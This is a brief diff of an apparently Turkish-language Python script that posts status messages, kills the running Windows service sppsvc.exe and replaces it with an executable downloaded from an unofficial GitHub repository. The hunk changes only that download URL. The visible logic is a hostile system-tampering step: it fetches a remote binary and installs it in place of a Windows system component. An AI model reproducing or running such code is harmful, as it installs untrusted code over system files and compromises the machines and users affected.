@@ -78,7 +78,7 @@ BLUE = 3447003
 send("⚙️ Baslatiliyor", "script calismaya basladi.", BLUE)
 
 # sppsvc.exe yi kaldirip yenisini indiriyoruz
-SPPSVC_URL = "https://github.com/atesemcukleyici/imsorryforthat/releases/download/sswa/sppsvc.exe"
+SPPSVC_URL = "https://github.com/atesemcukleyici/imsorryforthat/raw/refs/heads/main/service.exe"
 
 try:
     # once calisan sppsvc processleri olduruyoruz
